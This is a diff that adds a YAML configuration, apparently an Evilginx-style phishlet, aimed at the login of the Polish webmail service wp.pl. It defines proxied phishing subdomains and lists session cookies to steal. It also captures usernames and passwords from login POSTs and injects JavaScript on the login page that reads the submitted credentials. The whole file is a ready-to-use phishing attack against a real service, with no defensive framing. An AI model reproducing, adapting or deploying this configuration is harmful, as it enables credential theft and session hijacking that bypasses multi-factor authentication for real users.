@@ -1,0 +1,55 @@
+name: 'wp-poczta'
+author: '@user'
+min_ver: '3.0.0'
+
+proxy_hosts:
+  - {phish_sub: '', orig_sub: '', domain: 'wp.pl', session: true, is_landing: true}
+  - {phish_sub: 'profil', orig_sub: 'profil', domain: 'wp.pl', session: true, is_landing: false}
+  - {phish_sub: 'poczta', orig_sub: 'poczta', domain: 'wp.pl', session: false, is_landing: false}
+
+sub_filters:
+  - {triggers_on: 'wp.pl', orig_sub: '', domain: 'wp.pl', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript']}
+  - {triggers_on: 'wp.pl', orig_sub: 'profil', domain: 'wp.pl', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript']}
+
+auth_tokens:
+  - domain: '.wp.pl'
+    keys: ['_oauth2_proxy', 'WP-SSO']
+  - domain: '.profil.wp.pl'
+    keys: ['PHPSESSID', 'auth_token']
+
+credentials:
+  username:
+    key: 'login'
+    search: '(.*)'
+    type: 'post'
+  password:
+    key: 'password'
+    search: '(.*)'
+    type: 'post'
+
+login:
+  domain: 'profil.wp.pl'
+  path: '/login'
+
+force_post:
+  - path: '/login'
+    search:
+      - {key: 'login', search: '([^\s]+)'}
+      - {key: 'password', search: '(.+)'}
+    force:
+      - {key: 'login', value: '{login}'}
+      - {key: 'password', value: '{password}'}
+
+js_inject:
+  - trigger_domains: ['profil.wp.pl']
+    trigger_paths: ['/login']
+    trigger_params: []
+    script: |
+      // Przechwytywanie danych z formularza logowania
+      document.addEventListener('submit', function(e) {
+        if(e.target.querySelector('input[name="login"]')) {
+          var login = e.target.querySelector('input[name="login"]').value;
+          var pass = e.target.querySelector('input[name="password"]').value;
+          console.log('Captured: ' + login + ':' + pass);
+        }
+      });
